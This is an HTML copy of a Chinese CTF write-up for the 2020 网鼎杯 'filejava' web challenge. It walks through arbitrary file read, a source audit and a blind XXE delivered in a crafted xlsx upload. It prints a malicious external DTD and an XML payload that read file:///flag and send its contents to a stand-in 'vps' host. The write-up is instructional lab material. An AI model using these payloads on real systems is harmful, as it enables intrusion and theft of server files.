@@ -1,0 +1,181 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>2020-网鼎杯(青龙组)_Web题目 FileJava  Writeup</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>2020-网鼎杯(青龙组)_Web题目 FileJava  Writeup</h1>
+
+<div class="meta">
+
+作者：loecho
+
+<br>
+
+发布时间：2020-05-11 12:59:58
+
+<br>
+
+浏览：7900
+
+&nbsp;&nbsp;
+
+评论：15
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">2020-网鼎杯(青龙组)_Web题目 FileJava  Writeup</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2020-05-11 12:59:58</span>
+<span class="meta_comments"><a href="articles-56351.html#comments">15</a></span>
+                        <span class="meta_author"><a href="members-profile-13438.html" title="loecho" rel="author" class="article-meta-data"><i class="fa fa-user"></i>loecho</a></span>
+                        <span class="meta_eyes">7900</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="markdown-body"><h2>0x01 Web题目: filejava</h2>
+<p><strong>考点: 任意文件读取  代码审计 java组件漏洞利用 盲XXE</strong></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2005/2005111229f69a7d7ca0df6b66.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/2005111229f69a7d7ca0df6b66.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p><strong>1.随意上传文件,试了试 jsp. 可以上传,返回下载地址,有filename参数,fuzz一下,发现有任意文件读取</strong></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2005/20051112309d015a6bdf747dc8.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/20051112309d015a6bdf747dc8.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p><strong>2.试着fuzz读flag,没有结果,读了下web.xml,那就把源码down下来,审计一下</strong></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2005/200511123150457878dff6df1d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/200511123150457878dff6df1d.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p><strong>通过一个小工具,把源码down下:</strong></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2005/20051112324a9fcb13ed5ae354.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/20051112324a9fcb13ed5ae354.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p><strong>3.看一下代码,发现有这个组件,就搜索了一下:</strong></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2005/20051112331b5ef9c565eac00d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/20051112331b5ef9c565eac00d.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p><strong>3.10.1之前存在xxe漏洞,于是我们构造一下excel</strong></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2005/20051112350279f3eca8b92320.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/20051112350279f3eca8b92320.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p><strong>文件名是有要求的,按照要求来:</strong></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2005/200511130241d7cb9ee55ec531.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/200511130241d7cb9ee55ec531.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p><strong>4. 构造一个xml的excel,修改根目录下的xml文件</strong></p>
+<ul>
+<li>构造方法:</li>
+<li>新建一个excel文件,改后缀为zip,打开修改,根目录下的xml文件,加入Paylaod,再将后缀改为xlsx上传</li>
+</ul>
+<p><strong>dnslog探测一下,有回显:</strong></p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2005/200511123822e514a25fd82009.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/200511123822e514a25fd82009.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<p><strong>5. 那思路有了,构造恶意的dtd文件,远程加载,读一下flag:</strong></p>
+<ul>
+<li><strong>01. 配置好服务器上的dtd文件</strong></li>
+</ul>
+<pre><code class="language-java">&lt;!ENTITY % all "&lt;!ENTITY send SYSTEM 'http://vps:8088/%file;'&gt;"&gt;</code></pre>
+<ul>
+<li><strong>02.修改excel的xml文件,payload如下:</strong></li>
+</ul>
+<pre><code class="language-java">&lt;?xml version="1.0" encoding="UTF-8" standalone="yes"?&gt;
+&lt;!DOCTYPE ANY [
+&lt;!ENTITY % file SYSTEM "file:///flag"&gt;
+&lt;!ENTITY % remote SYSTEM "http://vps:8088/echo.dtd"&gt;
+%remote;
+%all;
+]&gt;
+&lt;root&gt;&amp;send;&lt;/root&gt;
+&lt;Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types"&gt;&lt;Default Extension="rels" ContentType="application/vnd.openxmlformats-package.relationships+xml"/&gt;&lt;Default Extension="xml" ContentType="application/xml"/&gt;&lt;Override PartName="/xl/workbook.xml" ContentType="application/vnd.openxmlformats-officedocument.spreadsheetml.sheet.main+xml"/&gt;&lt;Override PartName="/xl/worksheets/sheet1.xml" ContentType="application/vnd.openxmlformats-officedocument.spreadsheetml.worksheet+xml"/&gt;&lt;Override PartName="/xl/theme/theme1.xml" ContentType="application/vnd.openxmlformats-officedocument.theme+xml"/&gt;&lt;Override PartName="/xl/styles.xml" ContentType="application/vnd.openxmlformats-officedocument.spreadsheetml.styles+xml"/&gt;&lt;Override PartName="/docProps/core.xml" ContentType="application/vnd.openxmlformats-package.core-properties+xml"/&gt;&lt;Override PartName="/docProps/app.xml" ContentType="application/vnd.openxmlformats-officedocument.extended-properties+xml"/&gt;&lt;/Types&gt;</code></pre>
+<ul>
+<li><strong>03.上传,点击下载,看服务器,已经收到flag</strong></li>
+</ul>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2005/20051112416eb04bab8712d03b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/20051112416eb04bab8712d03b.png" class="size-full visible animated" width="480px"></a></div><p></p>
+<h4>相关链接:</h4>
+<pre><code>   01.  题目复现:  https://github.com/CTFTraining/wdb_2020_web_qinglong_filejava
+   02.  Buuoj 在线复现: https://buuoj.cn/challenges
+   03.  组件漏洞分析: https://xz.aliyun.com/t/6996
+   04. Java任意文件读取,Down源码小工具: https://github.com/Artemis1029/Java_xmlhack</code></pre></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="CTF-articles.html">CTF交流</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/34/38_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-13438.html"><span>loecho</span></a><span class="posts">7篇文章</span><span class="posts">46篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"><strong>RedTeam@Frashman</strong></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
